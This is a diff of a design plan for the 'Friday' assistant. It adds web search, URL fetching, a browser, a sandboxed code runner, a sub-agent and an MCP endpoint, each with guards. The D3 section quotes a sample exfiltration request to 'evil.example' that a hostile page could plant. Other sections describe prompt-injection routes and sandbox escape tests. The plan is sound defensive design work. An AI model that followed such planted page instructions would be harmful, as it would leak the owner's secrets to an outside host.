@@ -3,9 +3,10 @@
 Status: written 2026-12-05 after Phase 16 closed on `integ/phase-13`
 (`docs/research/2026-12-friday-v2-plan.md` §D Phase 17; owner decisions
 v2-d2: code only through a sandbox, gated; v2-d6: SearXNG sidecar locally
-first). Integration branch: `integ/phase-13`. Everything stays on this Mac:
+first); revised the same day after an independent review (REVISE: 6
+major, 8 minor). Integration branch: `integ/phase-13`. Everything stays on this Mac:
 no new published port; the only new listener is a path on the existing
-`127.0.0.1:8001` web port (the MCP endpoint, D8). Every new sidecar is
+`127.0.0.1:8001` web port (the MCP endpoint, D9). Every new sidecar is
 behind a compose **profile, off by default** (the Mac has 8 GB and Postgres
 already crashes under memory pressure).
 
@@ -51,6 +52,9 @@ private address; an MCP client can read and propose, never decide.
   does an SSRF-guarded, IP-pinned, redirect-checked, byte-capped GET for a
   **fixed** host per operation; the guard itself is
   `connectors/http_guard.py` (`is_public` `:43`, `resolve_public` `:72`).
+  `fetch` builds only `https` URLs on port 443. `connectors.reads`'
+  `execute(*, workspace, actor, args, channel)` and `start_async` take no
+  `ToolCallContext`, and `ToolCallContext` carries no conversation id.
   There is no arbitrary-URL fetch, no HTML extraction, no web search and no
   browser anywhere in the backend (no `searx`, `playwright`, `readability`
   in `backend/pyproject.toml` or the compose files; `@playwright/test` is a
@@ -73,6 +77,13 @@ private address; an MCP client can read and propose, never decide.
   ordinary messages. `voice.VoiceTurnTrace` (`voice/models.py:34`) holds
   timings only, no text. There is **no** full-text search: no
   `SearchVector`, `GinIndex` on text, or `pg_trgm` anywhere in `backend/`.
+  Neither `Conversation` nor `Message` has a trash/deleted field.
+- **Tasks.** `tasks.Task.Status` is open/done/cancelled only; the chat's
+  task draft is confirmed on web from a draft message
+  (`draft_message_id`) — nothing an external client could reuse.
+- **Memory search.** `memory/retrieval/hybrid.py` embeds the query through
+  the gateway and falls back to full-text only on `GatewayError`.
+- **PATs** have no scope field.
   The chat page is `frontend/src/app/(shell)/chat/page.tsx`.
 - **Code execution.** Flow step kinds are `read, transform, foreach, notify,
   llm, approval` (`flows/schema.py:20`) — no code step (v2-d2). The harness
@@ -105,6 +116,7 @@ private address; an MCP client can read and propose, never decide.
 | `session_search` | read, sync, `personal` | `assistant` (assistant → tools is allowed) | `register_read_tool` |
 | `agent_delegate` | read, async, `firm` | `agents` (agents → tools allowed) | `register_read_tool` |
 | `code_run` | gated `ToolSpec` | new kernel app `sandbox` | `register_tool` |
+| `task_create` (D9) | gated `ToolSpec` | `tasks` (tasks → tools) | `register_tool` |
 | MCP endpoint | HTTP view | new kernel app `mcp_server` | — |
 
 New kernel apps `sandbox` and `mcp_server` join every kernel-wide contract
@@ -135,7 +147,9 @@ them on in `/connectors`.
 - `web_search(query, max_results≤8, language?)` → title, URL, snippet per
   hit (projection, lists capped, each field length-capped), fenced as
   `<connector_result source="web" tool="web_search">`. Only `http(s)`
-  result URLs survive; the query is never logged, only its hash
+  result URLs survive; the query is capped at 200 chars (a search query
+  is itself an outbound channel — ADR-021 records the residual risk); it
+  is never logged, only its hash
   (`connector.read` audit unchanged). Per-workspace rate limit
   `WEB_SEARCH_PER_HOUR` (default 60).
 - A keyed API provider (Brave/Tavily through the credential vault) is
@@ -147,12 +161,19 @@ them on in `/connectors`.
   the Phase 15 executor's guarded dial (generalised from a fixed host to a
   validated URL: DNS name only, every address public, IP-pinned, no proxy
   env, same-host https redirects ≤ 3 with the guard re-run, `text/html` /
-  `text/plain` only, 2 MB streamed cap, 10 s deadline). Ports 80/443 only;
-  no userinfo; no IP literals.
+  `text/plain` only, 2 MB streamed cap, 10 s deadline). This **extends**
+  the executor (today `https`/443 only) to `http`/80 as well; ports 80/443
+  only; no userinfo; no IP literals.
 - Extraction: `readability-lxml` (+ `lxml`, pinned and hash-locked) with
   network and entity resolution off; output plain text with headings,
   capped at `CONNECTOR_RESULT_MAX_CHARS`; links dropped except a capped
   list of absolute `http(s)` URLs. Fenced like D2.
+- **Context plumbing (first commit of branch 3).** `ToolCallContext` gains
+  `conversation_id` (an opaque string, empty outside a chat turn);
+  `connectors.reads.register_reads`/`perform_read` pass `context` through
+  to `execute` and `start_async` for manifests that set `accepts_context`
+  (`web_search`, `web_fetch`, `browser_read`, `browser_screenshot`). The
+  assistant fills it; `connectors` still never imports `assistant`.
 - **Provenance rule (exfiltration guard).** A page can carry instructions
   that ask the model to fetch `https://evil.example/?q=<secret>`. So the
   URL must be either (a) present verbatim in the owner's own message of the
@@ -162,7 +183,10 @@ them on in `/connectors`.
   `WebSeenUrl` table, workspace + conversation scoped, 24 h retention).
   Anything else → `ReadToolError("url_not_provided")` with a Friday
   template ("Bu adresi mesajında yazarsan açarım."). In a flow `url` is a
-  `scope_field` (literal only).
+  `scope_field` (literal only). A delegate child (D7) runs with the
+  **parent's** `conversation_id`, so rule (b) applies to URLs its own
+  `web_search` returned; rule (a) never applies to a child (its task text
+  is model-written, so `source_text` is empty).
 - No cookies, no auth headers, no POST: a fetch is anonymous.
 
 ### D4 — Browser sidecar and egress proxy
@@ -184,7 +208,9 @@ them on in `/connectors`.
   when the host is on the **owner allowlist** pushed from Friday
   (`BrowserAllowedHost`, workspace-scoped, edited on `/connectors` by the
   owner only; the worker sends the current list with each call, the proxy
-  holds it per call id) **and** every resolved address passes the
+  holds it per call id: Chromium authenticates to the proxy with
+  `Proxy-Authorization` user=`call_id`, password=`BROWSER_SERVICE_TOKEN`;
+  a call's allowlist expires with the call, at most 60 s) **and** every resolved address passes the
   `http_guard.is_public` rule (copied logic, pinned dial, no DNS rebinding);
   ports 80/443 only. Subresources from non-allowlisted hosts are refused
   (pages may render incompletely — accepted). `--proxy-bypass-list` is
@@ -225,9 +251,12 @@ them on in `/connectors`.
 - Service `assistant.search.search_messages(actor, workspace, q, limit)`:
   `Message.objects.for_actor(actor, workspace)` restricted to conversations
   `created_by=actor` (never another member's, even in a company
-  workspace), excluding trashed conversations, ranked by `ts_rank` then
+  workspace), ranked by `ts_rank` then
   recency, snippets via `ts_headline` capped at 200 chars; `q` parsed with
-  `websearch_to_tsquery` (no raw tsquery syntax).
+  `websearch_to_tsquery('simple', q)` (no raw tsquery syntax); the query
+  expression matches the index expression exactly, and a test asserts the
+  plan uses the index (the `session_search_index` preflight runs the same
+  `EXPLAIN`).
 - Read tool `session_search(query, limit≤10)`: `personal` class (it marks
   the conversation `personal_data` like any personal read), channels web
   and node_voice only (no flow in v1), fenced `source="sessions"` because
@@ -235,8 +264,8 @@ them on in `/connectors`.
 - UI: a search box on `/chat` (`GET /api/v1/assistant/search?q=` through a
   BFF route), results link to the conversation; same scoping; throttled
   with the `chat` scope.
-- No new text store: the index is over the existing column; trashed or
-  purged messages disappear from results with their rows (ADR-009).
+- No new text store: the index is over the existing column; a deleted
+  conversation's messages disappear from results with their rows.
 
 ### D7 — `agent_delegate` (bounded sub-agent)
 - An **async read tool** registered by `agents`: `agent_delegate(task)`
@@ -245,8 +274,10 @@ them on in `/connectors`.
   (existing `PendingFollowUp`).
 - The child gets **its own context**: the task text only (no conversation
   history, no memory overlay, no firm profile), and may call only a closed
-  list of read tools: `web_search`, `web_fetch`, `browser_read`,
-  `session_search` (only if the parent turn could), knowledge retrieval.
+  list of read tools: `web_search`, `web_fetch`, `browser_read` and
+  knowledge retrieval (firm). **No `session_search`** and no personal
+  read: a delegate reads untrusted pages, so it must hold no personal data
+  it could be talked into sending out through a search query or URL.
   It can never call `agent_delegate` (depth 1), a gated tool or a
   connector write; it proposes nothing.
 - Loop: a `agent.delegate` planner call picks the next read or "done",
@@ -257,8 +288,8 @@ them on in `/connectors`.
   the child's prompt fenced; the summary returned to the parent is itself
   fenced as `source="delegate"` (it was built from untrusted pages).
 - Data class: the child inherits the parent conversation's
-  `personal_data` (personal-data providers only when set); if it runs
-  `session_search` the parent conversation is marked `personal_data`.
+  `personal_data` flag for provider routing (personal-data providers only
+  when set), but its task text is the only parent content it sees.
 - Channels: web only in v1. One running delegate per conversation; a
   per-workspace daily cap `AGENT_DELEGATE_PER_DAY` (20).
 
@@ -267,24 +298,36 @@ them on in `/connectors`.
   python, code, input_json?)`. The card shows the full code and the input
   (truncated display, full hash). Approve on web → `dispatch` sends it to
   the runner; the result (stdout/stderr ≤ 16 KB each, exit code, duration)
-  is stored on `CodeRun` and appended as a follow-up message fenced
-  `source="sandbox"`.
-- Sidecar `code-runner`, profile `sandbox`: a Friday-written stdlib server
-  that runs each job as a fresh child process under a separate uid with
+  is stored on `CodeRun` and shown to the owner on the card
+  (`describe_execution`) and `/approvals` only — no follow-up message and
+  no model text in v1 (`sandbox` cannot import `assistant`, and a gated
+  dispatch runs outside the turn that proposed it).
+- Sidecar `code-runner`, profile `sandbox`: a Friday-written stdlib server.
+  The container keeps **only** `CAP_SETUID` and `CAP_SETGID`
+  (`cap_drop: ALL`, `cap_add` those two); the runner starts as root inside
+  the container, reads `CODE_RUNNER_TOKEN` from a root-owned 0400 file into
+  memory, then serves. Each job is a fresh child: fork, `setgroups([])`,
+  `setgid`/`setuid` to a fixed unprivileged uid (no capabilities left,
+  `no-new-privileges` stops regaining them), then `exec` with
   `RLIMIT_CPU` 10 s, `RLIMIT_AS` 256 MB, `RLIMIT_NPROC`, `RLIMIT_FSIZE`
   1 MB, a scrubbed environment, `-I -S` Python, cwd in a per-job tmpfs
   dir, killed at a 15 s wall clock. Container: `read_only`, tmpfs `/tmp`,
-  `cap_drop: ALL`, `no-new-privileges`, `pids_limit: 64`, `mem_limit:
-  384m`, non-root, the default seccomp profile, **no egress**: only the
-  internal `sandbox` network (runner + worker; the worker listens on
-  nothing). The runner's shared secret (`CODE_RUNNER_TOKEN`) is never in
-  the child's environment and unreadable by the child's uid.
+  `no-new-privileges`, `pids_limit: 64`, `mem_limit: 384m`, the default
+  seccomp profile, **no egress**: only the internal `sandbox` network
+  (runner + worker). The child shares the runner's network namespace, so
+  it can reach the runner's own port and the worker: the runner
+  authenticates every request with the token and the worker opens no
+  listener. The token is never in the child's environment, and the
+  child's uid cannot read the token file, the runner's memory or
+  `/proc/<runner>/environ`.
 - No packages beyond the stdlib in v1; no file inputs other than
   `input_json` (≤ 64 KB). Flows may propose `code_run` through an
   `approval` step only (v2-d2); it is never on an unattended allowlist.
 - An **escape suite** (closeout) runs against the real runner: DNS and
   TCP out fail, the worker/web/Postgres/Redis hosts are unreachable, the
-  token and `/proc/1/environ` are unreadable, writes outside the tmpdir
+  token file, the runner's memory and `/proc/<runner>/environ` are
+  unreadable by the job uid, the runner refuses an unauthenticated request
+  from the job, writes outside the tmpdir
   fail, fork bombs and memory hogs are killed, output is capped. The
   go/no-go requires zero passes for the attacker.
 
@@ -299,8 +342,13 @@ them on in `/connectors`.
   by the owner, bound to the personal workspace, 90-day expiry), accepted
   **only** at this endpoint; every other PAT kind is refused here and an
   `mcp` token is refused everywhere else. New request channel `mcp`
-  (`core/channels.py`), added to `NO_READ_CHANNELS` so no connector read
-  can ever run over it, and to `RequestedChannel`. Rate limit per token
+  (`CHANNEL_MCP` in `core/channels.py`), added to `NO_READ_CHANNELS` in
+  `tools/registry.py` so no connector read can ever run over it, and to
+  `RequestedChannel` (choices-only migration); the existing PAT
+  authenticators gain an explicit refusal of `kind=mcp` (tested).
+  `PersonalAccessToken` gains `scopes` (JSON list, default `["firm"]`,
+  migration; only `mcp` tokens may carry anything else), set by the mint
+  serializer. Rate limit per token
   (`MCP_RATE`, 60/min). Every call audited `mcp.call` (tool, outcome,
   token prefix; never arguments' text).
 - Tools (Friday-authored names and descriptions, strict argument schemas):
@@ -309,17 +357,26 @@ them on in `/connectors`.
     payload values), `memory_search` and `session_search` — the last two
     return personal data to an **external** model, so they are off unless
     the token carries the `personal` scope, which the owner ticks at mint
-    time under a warning; default scope `firm` only.
-  - propose: `propose_task` (creates a task draft in the proposed state the
-    owner confirms on web, existing task-draft path) and
-    `propose_approval(tool, args)` → `create_request(origin=mcp, channel=
-    mcp)` for a `user_invocable`, `proposable` tool only — the owner decides
-    on web like any other card. New `Origin.MCP`.
+    time under a warning; default scope `firm` only. `memory_search` over
+    MCP is **full-text only** (no query embedding, so no gateway call);
+    `session_search` is D6's service.
+  - propose: `propose_task(title, notes?)` → a new gated tool
+    `task_create` (`ToolSpec`, `create_request(origin=mcp, channel=mcp)`):
+    approving the card creates the `Task`; and `propose_approval(tool,
+    args)` → `create_request(origin=mcp, channel=mcp)` only for a tool on
+    the closed `MCP_PROPOSABLE_TOOLS` allowlist (code-defined; `task_create`
+    and the existing low-risk writes; **never** `browser_act`, `code_run`,
+    `channel_send`, deploys or purges), at most 10 pending `mcp`-origin
+    cards per workspace. Every such card shows "Claude Code önerdi"
+    (origin `mcp`); the owner decides on web like any other card. New
+    `Origin.MCP` (choices-only migration).
   - **No** decide, delete, send, run, or settings tool; ADR-004 holds:
     the client can never approve, and `approvals` refuses decisions over
     `mcp` by the existing web-only check.
-- No LLM call happens inside Friday for an MCP call (no `ModelUsage`
-  needed); results are plain JSON text, size-capped.
+- No MCP tool makes an LLM or embedding call inside Friday (the
+  full-text rule above is what guarantees it, and a test asserts the
+  gateway is never called on the MCP path); results are plain JSON text,
+  size-capped.
 - Docs: `docs/mcp/friday-server.md` with the Claude Code config snippet
   (`claude mcp add --transport http friday http://127.0.0.1:8001/api/v1/mcp
   --header "Authorization: Bearer …"`), the token is the owner's to paste.
@@ -330,8 +387,10 @@ them on in `/connectors`.
   Friday as an MCP server": the provenance rule (D3), the browser egress
   allowlist (D4), credential-field refusal (D5), delegate bounds (D7), the
   sandbox threat model (D8), the `mcp` channel/origin and the `personal`
-  scope warning (D9); amends ADR-010 (new no-read channel) and ADR-004
-  (new origin, no new decider). Written by branch 2.
+  scope warning (D9) and the residual search-query channel (D2); amends
+  ADR-010 (new no-read channel) and ADR-004 (new origin, no new decider).
+  Written by branch 2 (web sections); branches 4, 5, 6, 7 and 8 amend it
+  in the same branch that lands each mechanism.
 - `.env.example` gains every new setting with safe defaults; no real
   values. Sidecar images: SearXNG owner-pinned, Playwright base pinned in
   the Dockerfile, runner and proxy built from the repo.
@@ -366,7 +425,9 @@ APPROVE before merge into `integ/phase-13`)
    sandbox escape suite and browser egress suite (marked to run against the
    real sidecars when their profile is up, skipped otherwise, never in the
    default CI path), runbook `docs/runbooks/agent-tools.md` with owner
-   steps, v2 plan §G.
+   steps (including the memory budget: the `browser` (1 GB + 256 MB shm),
+   `search` (256 MB) and `sandbox` (384 MB) profiles are not run together
+   with the voice or `signal` profiles on the 8 GB Mac), v2 plan §G.
 
 ## Tests (every branch)
 - **Permission matrix (role × endpoint)** for every new API: search
@@ -380,7 +441,8 @@ APPROVE before merge into `integ/phase-13`)
 - **Untrusted content**: every fetched/search/browser/delegate/sandbox
   result is fenced; fence words inside a page are neutralised; a page
   asking to fetch an unseen URL gets `url_not_provided`; a page asking to
-  approve anything produces no card.
+  approve anything produces no card; inside a delegate, a page asking to
+  search for a stored personal fact finds no personal read to call.
 - **SSRF / egress**: private, loopback, link-local, CGNAT, IPv4-mapped
   IPv6, DNS-rebinding, redirect-to-private, userinfo, non-80/443 port —
   all refused by `web_fetch` and by the proxy; WebRTC off.
